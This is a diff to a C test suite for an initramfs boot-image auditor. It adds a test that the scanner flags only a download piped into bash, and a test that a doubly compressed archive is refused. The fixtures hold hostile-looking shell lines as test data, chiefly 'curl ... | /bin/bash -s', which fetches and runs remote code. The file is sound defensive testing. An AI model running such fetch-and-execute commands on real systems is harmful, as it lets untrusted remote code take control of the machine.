@@ -173,13 +173,33 @@ static void test_fetch_needs_shell_pipe(void) {
         "imgheader=$(curl -sIL \"$liveurl\")\n"          /* dracut livenet: a download, not a payload */
         "curl -s http://x/a | sha256sum\n"
         "wget -qO- http://x/b || true\n"
+        "curl -fsS http://x/d -o /run/d || sh /run/fallback\n"  /* logical OR, not a pipe */
         "curl -fsSL http://x/c |/bin/bash -s\n";
     size_t len = cpio_build(cpio_buf, "scripts/init-top/net", script, sizeof(script) - 1);
     initramfs_scan_result_t res;
     ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "Audit must succeed");
     ASSERT_INT_EQ(res.threats_detected, 1, "Only the download piped into bash is flagged");
-    ASSERT_INT_EQ((int)res.findings[0].line_number, 4, "Flagged line is the bash pipe");
+    ASSERT_INT_EQ((int)res.findings[0].line_number, 5, "Flagged line is the bash pipe");
     TEST_PASS("test_fetch_needs_shell_pipe");
+}
+
+static void test_nested_compression_rejected(void) {
+    TEST_START("test_nested_compression_rejected");
+    if (!tool_available("gzip")) return;
+    static uint8_t cpio_buf[CPIO_BUF_CAP];
+    size_t len = cpio_build(cpio_buf, "init", G_MALICIOUS_INIT, strlen(G_MALICIOUS_INIT));
+    uint8_t *gz = NULL, *gz2 = NULL;
+    size_t gz_len = 0, gz2_len = 0;
+    ASSERT_INT_EQ(compress_with("gzip", cpio_buf, len, &gz, &gz_len), BOOTO_OK, "gzip once");
+    ASSERT_INT_EQ(compress_with("gzip", gz, gz_len, &gz2, &gz2_len), BOOTO_OK, "gzip twice");
+    initramfs_scan_result_t res;
+    booto_error_t once = initramfs_audit_buffer(gz, gz_len, &res);
+    booto_error_t twice = initramfs_audit_buffer(gz2, gz2_len, &res);
+    free(gz);
+    free(gz2);
+    ASSERT_INT_EQ(once, BOOTO_OK, "One compression layer is audited");
+    ASSERT_INT_EQ(twice, BOOTO_ERR_CORRUPT_DATA, "A second layer (unbootable, two RAM caps) is refused");
+    TEST_PASS("test_nested_compression_rejected");
 }
 
 static void test_exec_capture_output_cap(void) {
@@ -310,6 +330,7 @@ int main(void) {
     test_truncated_and_garbage_rejected();
     test_padded_line_detected();
     test_fetch_needs_shell_pipe();
+    test_nested_compression_rejected();
     test_yara_on_elf_entry();
     test_exec_capture_output_cap();
     test_exec_capture_sandboxed();
